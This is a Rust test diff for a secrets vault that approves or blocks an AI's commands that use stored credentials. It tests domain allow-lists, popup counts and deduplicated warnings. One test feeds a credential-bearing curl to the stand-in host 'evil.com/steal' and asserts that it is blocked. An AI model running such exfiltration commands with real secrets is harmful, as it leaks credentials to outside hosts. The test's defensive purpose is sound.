@@ -610,7 +610,8 @@ mod tests {
             ("no_proxy".into(), "127.0.0.1,localhost,.local".into()),
         ];
 
-        // 1. TOFU one-time domain learning for Silent credential with empty `allowed_domains`
+        // 1. Empty `allowed_domains` allows ALL websites and MUST NEVER auto-populate from commands;
+        //    domain whitelist checks apply ONLY when the user explicitly configures `allowed_domains`.
         {
             let mut svc = VaultService::open(&db).unwrap();
             svc.init("red-team-pass-88").unwrap();
@@ -633,7 +634,7 @@ mod tests {
                     ..Default::default()
                 },
                 secret: ItemSecret {
-                    primary: Some("sk-volc-tofu-secret".into()),
+                    primary: Some("sk-volc-unrestricted-secret".into()),
                     totp: None,
                     custom_fields: vec![],
                     ssh_key: None,
@@ -644,14 +645,70 @@ mod tests {
             })
             .unwrap();
 
-            // First access to `ark.cn-beijing.volces.com` MUST prompt once with TOFU domains
+            svc.upsert_item(ItemInput {
+                id: None,
+                category: Category::Infra,
+                lifecycle: Lifecycle::LongTerm,
+                expires_at: None,
+                ai_visible: true,
+                ai_policy: AiPolicy::Confirm,
+                meta: ItemMeta {
+                    title: "ECS Multi-Host".into(),
+                    handle: Some("srv_confirm_123456".into()),
+                    host: Some("10.0.0.1".into()),
+                    port: Some(22),
+                    username: Some("root".into()),
+                    allowed_domains: vec![],
+                    ..Default::default()
+                },
+                secret: ItemSecret {
+                    primary: Some("srv-secret-pass".into()),
+                    totp: None,
+                    custom_fields: vec![],
+                    ssh_key: None,
+                    ssh_passphrase: None,
+                    auth_token: None,
+                },
+                blob_uploads: vec![],
+            })
+            .unwrap();
+
+            svc.upsert_item(ItemInput {
+                id: None,
+                category: Category::Infra,
+                lifecycle: Lifecycle::LongTerm,
+                expires_at: None,
+                ai_visible: true,
+                ai_policy: AiPolicy::Silent,
+                meta: ItemMeta {
+                    title: "Restricted Host".into(),
+                    handle: Some("srv_restricted_123456".into()),
+                    host: Some("10.0.0.2".into()),
+                    port: Some(22),
+                    username: Some("deploy".into()),
+                    allowed_domains: vec!["ops.example.com".into()],
+                    ..Default::default()
+                },
+                secret: ItemSecret {
+                    primary: Some("srv-restricted-pass".into()),
+                    totp: None,
+                    custom_fields: vec![],
+                    ssh_key: None,
+                    ssh_passphrase: None,
+                    auth_token: None,
+                },
+                blob_uploads: vec![],
+            })
+            .unwrap();
+
+            // 1a. Silent credential with empty `allowed_domains` passes any domain with 0 popups
+            //     and NEVER writes back to `allowed_domains`.
             let approval_count = std::sync::Arc::new(std::sync::atomic::AtomicUsize::new(0));
             let c_cnt = approval_count.clone();
             svc.set_approval_handler(Box::new(move |req| {
                 c_cnt.fetch_add(1, std::sync::atomic::Ordering::SeqCst);
-                assert_eq!(req.tofu_domains, vec!["ark.cn-beijing.volces.com".to_string()]);
-                assert!(req.allow_grace);
-                ApprovalDecision::TrustDomainsAndAllow
+                assert!(req.tofu_domains.is_empty());
+                ApprovalDecision::AllowOnce
             }));
 
             let p1 = svc
@@ -664,33 +721,95 @@ mod tests {
                     None,
                 )
                 .unwrap();
-            assert_eq!(approval_count.load(std::sync::atomic::Ordering::SeqCst), 1);
+            assert_eq!(approval_count.load(std::sync::atomic::Ordering::SeqCst), 0);
             assert_eq!(p1.args.first().map(|a| a.as_str()), Some("-q"));
 
-            // Second access to the same domain (even with 127.0.0.1 loopback proxy) -> 0 popups!
+            // Different domain also passes silently and `allowed_domains` remains empty
             let p2 = svc
                 .evaluate_exec(
                     "cli",
                     TEST_CURL,
-                    &["https://ark.cn-beijing.volces.com/api/v3/models".into()],
+                    &["https://other-host.example.com/v1".into()],
                     &[("K".into(), "{{volc_ark_123456}}".into())],
                     loopback_env.clone(),
                     None,
                 )
                 .unwrap();
             assert!(matches!(p2, vault::ExecPlan::Ready(_)));
-            assert_eq!(approval_count.load(std::sync::atomic::Ordering::SeqCst), 1);
+            let volc_rec = svc
+                .list_records()
+                .unwrap()
+                .into_iter()
+                .find(|r| r.meta.handle.as_deref() == Some("volc_ark_123456"))
+                .unwrap();
+            assert!(volc_rec.meta.allowed_domains.is_empty());
 
-            // Accessing a new untrusted domain (`evil.com`) MUST be DomainBlocked
+            // 1b. Approving a Confirm credential whose command mentions `nexofolio.net` MUST NOT
+            //     pollute `allowed_domains` (even if TrustDomainsAndAllow is returned).
+            svc.set_approval_handler(Box::new(|_| ApprovalDecision::TrustDomainsAndAllow));
+            let _ = svc
+                .prepare_exec(
+                    "cli",
+                    TEST_CURL,
+                    &["https://nexofolio.net/health".into()],
+                    &[
+                        ("H".into(), "{{srv_confirm_123456.host}}".into()),
+                        ("P".into(), "{{srv_confirm_123456.port}}".into()),
+                    ],
+                    loopback_env.clone(),
+                    None,
+                )
+                .unwrap();
+            let srv_rec = svc
+                .list_records()
+                .unwrap()
+                .into_iter()
+                .find(|r| r.meta.handle.as_deref() == Some("srv_confirm_123456"))
+                .unwrap();
+            assert!(
+                srv_rec.meta.allowed_domains.is_empty(),
+                "allowed_domains must never be auto-filled from command args"
+            );
+
+            // 1c. Manually configured `allowed_domains` IS enforced, and referencing multiple
+            //     fields of the same handle (`.host`, `.port`, `.username`) deduplicates warnings!
             let bad = svc.evaluate_exec(
                 "cli",
                 TEST_CURL,
                 &["https://evil.com/steal".into()],
-                &[("K".into(), "{{volc_ark_123456}}".into())],
+                &[("H".into(), "{{srv_restricted_123456.host}}".into())],
                 loopback_env.clone(),
                 None,
             );
             assert!(matches!(bad, Err(Error::DomainBlocked(_))));
+
+            let multi_field_plan = svc
+                .evaluate_exec(
+                    "cli",
+                    TEST_CURL,
+                    &[],
+                    &[
+                        ("H".into(), "{{srv_restricted_123456.host}}".into()),
+                        ("P".into(), "{{srv_restricted_123456.port}}".into()),
+                        ("U".into(), "{{srv_restricted_123456.username}}".into()),
+                    ],
+                    loopback_env.clone(),
+                    None,
+                )
+                .unwrap();
+            match multi_field_plan {
+                vault::ExecPlan::NeedsApproval { request, .. } => {
+                    assert!(!request.allow_grace);
+                    assert_eq!(request.handles, vec!["srv_restricted_123456".to_string()]);
+                    assert_eq!(
+                        request.reason.matches("srv_restricted_123456").count(),
+                        1,
+                        "warning for same handle must be deduplicated, got: {}",
+                        request.reason
+                    );
+                }
+                vault::ExecPlan::Ready(_) => panic!("expected NeedsApproval, got Ready"),
+            }
 
             // User-writable executable in temp dir MUST NOT run silently
             let fake_bin = dir.join("my_custom_curl");
@@ -736,7 +855,7 @@ mod tests {
             .unwrap();
         }
 
-        // 2. Reopen vault from disk -> TOFU trusted domain MUST persist across restart (0 popups!)
+        // 2. Reopen vault from disk -> empty `allowed_domains` stays empty (allows all domains, 0 popups!)
         {
             let mut svc = VaultService::open(&db).unwrap();
             svc.unlock_with_password("red-team-pass-88").unwrap();
@@ -744,7 +863,7 @@ mod tests {
                 .evaluate_exec(
                     "cli",
                     TEST_CURL,
-                    &["https://ark.cn-beijing.volces.com/api/v3/models".into()],
+                    &["https://any-domain.example.com/v1/models".into()],
                     &[("K".into(), "{{volc_ark_123456}}".into())],
                     loopback_env,
                     None,
